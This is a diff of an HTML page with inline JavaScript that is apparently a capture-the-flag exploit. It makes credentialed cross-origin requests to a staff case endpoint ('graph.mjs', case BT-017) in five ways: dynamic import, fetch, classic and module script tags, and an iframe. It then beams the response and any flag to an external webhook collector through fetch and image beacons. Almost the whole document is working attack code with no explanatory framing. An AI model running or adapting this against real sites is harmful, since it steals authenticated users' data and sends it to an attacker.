@@ -1,17 +1,84 @@
-<!doctype html><meta charset="utf-8"><title>source docket</title><body>under review</body>
+<!doctype html>
+<meta charset="utf-8">
+<title>source docket</title>
+<body>under review</body>
 <script>
-const C="https://inspect.hookdeck.com/e/yd3cznnizrub1e";
-const G="https://127.0.0.1:8443/staff/cases/BT-017/graph.mjs";
-const D="https://127.0.0.1:8443/staff";
-const CASE="https://127.0.0.1:8443/staff/cases/BT-017";
-const R={t:"result"};
-const beam=o=>{const q="?r="+encodeURIComponent(JSON.stringify(o)).slice(0,3500);try{new Image().src=C+q;}catch{}try{fetch(C+q,{mode:"no-cors",keepalive:true}).catch(()=>{});}catch{}};
-try{const f=document.createElement("iframe");f.src=CASE;f.onload=()=>R.frame="ok";f.onerror=()=>R.frame="err";document.body.appendChild(f);}catch(e){R.frame="x";}
-(async()=>{
-  try{const r=await fetch(D,{credentials:"include",redirect:"manual"});R.dash=r.type;}catch(e){R.dash="err:"+e.message;}
-  try{const r=await fetch(G,{credentials:"include",redirect:"manual"});R.gman=r.type;}catch(e){R.gman="err:"+e.message;}
-  try{const r=await fetch(G,{credentials:"include"});const b=await r.text();R.status=r.status;const m=b.match(/HTB\{[^}]*\}/);R.flag=m?m[0]:null;if(!m)R.body=b.slice(0,100);}catch(e){R.read="err:"+e.message;}
-  beam(R);
+/*
+ * Carbon Slip — GitHub Pages edition.
+ * Pages serves this over HTTPS (secure context) so the credentialed loopback
+ * fetch to https://127.0.0.1:8443 is permitted. Pages is static, so beacons go
+ * to an EXTERNAL collector, not a local /collect. Paste your collector URL below
+ * (e.g. a fresh https://webhook.site/#!/view/... "Your unique URL").
+ */
+const COLLECT = "https://inspect.hookdeck.com/e/fw47mg3j10okyy";   // <-- CHANGE THIS
+const TARGET = "https://154.57.164.82:39822/staff/cases/BT-017/graph.mjs";
+const CASE   = "https://154.57.164.82:39822/staff/cases/BT-017";
+
+function send(tag, data) {
+  const qs = `t=${encodeURIComponent(tag)}&d=${encodeURIComponent(String(data).slice(0, 4000))}`;
+  try { fetch(`${COLLECT}?${qs}`, { keepalive: true, mode: "no-cors" }).catch(() => {}); } catch {}
+  try { new Image().src = `${COLLECT}?${qs}&_=${Math.random()}`; } catch {}
+}
+function report(vector, obj) {
+  try {
+    const ref = obj?.transfers?.find(t => t.id === "T-8814")?.reference
+             ?? obj?.transfers?.map(t => t.reference).join(" | ");
+    send(`FLAG_${vector}`, ref || JSON.stringify(obj));
+  } catch { send(`read_${vector}`, JSON.stringify(obj)); }
+}
+
+send("start", location.href);
+addEventListener("error", e => send("window_error", `${e.message} @ ${e.filename}:${e.lineno}`), true);
+
+// A) dynamic import()
+(async () => {
+  try { const m = await import(TARGET); report("import", m.caseGraph); }
+  catch (e) { send("import_err", e.message); }
 })();
-setTimeout(()=>beam(R),9000);
+
+// B) credentialed fetch + read body — the real read vector (needs CORS on graph.mjs)
+(async () => {
+  try {
+    const r = await fetch(TARGET, { credentials: "include" });
+    const body = await r.text();
+    send("fetch_ok", `${r.status} :: ${body}`);
+    try { report("fetch", JSON.parse(body.replace(/^export const caseGraph =\s*/, "").replace(/;\s*$/, ""))); } catch {}
+  } catch (e) { send("fetch_err", e.message); }
+})();
+
+// C) classic <script src> — proves the export double-lock
+(() => {
+  const s = document.createElement("script");
+  s.src = TARGET; s.crossOrigin = "use-credentials";
+  s.onload = () => { send("classic_load", "loaded as classic JS (NOT export-locked)"); try { if (window.caseGraph) report("classic_global", window.caseGraph); } catch {} };
+  s.onerror = () => send("classic_err", "classic <script src> failed (expected)");
+  document.head.appendChild(s);
+})();
+
+// D) module <script crossorigin=use-credentials> — reach/parse signal
+(() => {
+  const s = document.createElement("script");
+  s.type = "module"; s.crossOrigin = "use-credentials"; s.src = TARGET;
+  s.onload  = () => send("modscript_load", "module script loaded w/ credentials (CORS present)");
+  s.onerror = () => send("modscript_err", "module script blocked (no CORS / auth)");
+  document.head.appendChild(s);
+})();
+
+// E) no-cors fetch — proves the authenticated request REACHES :8443
+(async () => {
+  try {
+    const r = await fetch(TARGET, { credentials: "include", mode: "no-cors" });
+    send("nocors", `type=${r.type} status=${r.status}`);
+  } catch (e) { send("nocors_err", e.message); }
+})();
+
+// F) iframe the full case page — session rides (CSP is document-only); SOP-blocked read
+(() => {
+  const f = document.createElement("iframe");
+  f.src = CASE;
+  f.onload  = () => send("frame", "case page framed (session rides; read SOP-blocked)");
+  f.onerror = () => send("frame_err", "iframe failed");
+  document.body.appendChild(f);
+})();
 </script>
+
